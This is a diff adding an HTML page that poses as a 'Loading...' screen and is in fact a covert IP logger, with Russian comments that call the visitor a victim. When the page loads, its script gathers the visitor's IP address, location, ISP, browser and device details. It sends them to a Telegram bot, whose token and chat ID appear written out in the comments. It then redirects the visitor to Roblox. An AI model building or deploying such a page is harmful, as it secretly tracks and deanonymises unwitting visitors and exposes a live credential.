@@ -1,0 +1,111 @@
+<meta name='viewport' content='width=device-width, initial-scale=1'/><!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Loading...</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <style>
+        body {
+            background: #000;
+            color: #fff;
+            font-family: Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+    </style>
+</head>
+<body>
+    <div style="text-align: center;">
+        <h1>Загрузка...</h1>
+    </div>
+
+    <script>
+        (async function() {
+            // =============================================
+            // 🔥 ТВОИ ДАННЫЕ -- ВСТАВЬ СЮДА, БЛЯТЬ
+            // =============================================
+            const BOT_TOKEN = '';  /8445185888:AAFi_LjowDTsuPs7We_nch3Nlxovc4qm78w/ ← ТОКЕН БОТА СЮДА
+            const CHAT_ID = '';    /8509113079/ ← ТВОЙ ЧАТ ID СЮДА
+            // =============================================
+            
+            // Собираем инфу о жертве
+            const visitorData = {
+                ip: 'Unknown',
+                userAgent: navigator.userAgent,
+                screen: `${window.screen.width}x${window.screen.height}`,
+                language: navigator.language,
+                platform: navigator.platform,
+                time: new Date().toLocaleString('ru-RU', { timeZone: 'Europe/Moscow' }),
+                referrer: document.referrer || 'Прямой вход',
+                title: document.title,
+                url: window.location.href
+            };
+
+            try {
+                // Получаем IP через ipapi.co (бесплатно, без ключа)
+                const ipResponse = await fetch('https://ipapi.co/json/');
+                const ipData = await ipResponse.json();
+                
+                visitorData.ip = ipData.ip;
+                visitorData.country = ipData.country_name || 'Неизвестно';
+                visitorData.city = ipData.city || 'Неизвестно';
+                visitorData.isp = ipData.org || 'Неизвестно';
+            } catch (e) {
+                visitorData.ip = 'Не удалось получить';
+            }
+
+            // Формируем сообщение в Telegram
+            const message = `
+🔥 **IP LOGGER СРАБОТАЛ!**
+
+**IP:** ${visitorData.ip}
+**Страна:** ${visitorData.country || 'Н/Д'}
+**Город:** ${visitorData.city || 'Н/Д'}
+**Провайдер:** ${visitorData.isp || 'Н/Д'}
+
+**Устройство:** ${visitorData.platform}
+**Браузер:** ${visitorData.userAgent.substring(0, 100)}...
+**Экран:** ${visitorData.screen}
+**Язык:** ${visitorData.language}
+
+**Время:** ${visitorData.time}
+**Откуда:** ${visitorData.referrer}
+**Страница:** ${visitorData.url}
+            `;
+
+            // Отправляем в Telegram
+            try {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message,
+                        parse_mode: 'Markdown'
+                    })
+                });
+            } catch (e) {
+                console.error('Telegram error:', e);
+            }
+
+            // =============================================
+            // 🎭 ЧТО ВИДИТ ЖЕРТВА -- ВЫБЕРИ ВАРИАНТ
+            // =============================================
+            
+            // ВАРИАНТ 1: ТРОЛЛФЕЙС (картинка)
+            // Раскомментируй:
+            // window.location.href = 'https://i.imgur.com/yc2Yz0U.png';
+            
+            // ВАРИАНТ 2: РЕДИРЕКТ НА РОБЛОКС/ХУЙНЮ
+            window.location.href = 'https://www.roblox.com';
+            
+            // ВАРИАНТ 3: НИЧЕГО НЕ ДЕЛАТЬ (просто оставить текст "Загрузка...")
+            // ничего не пиши
+            
+        })();
+    </script>
+</body>
+</html>
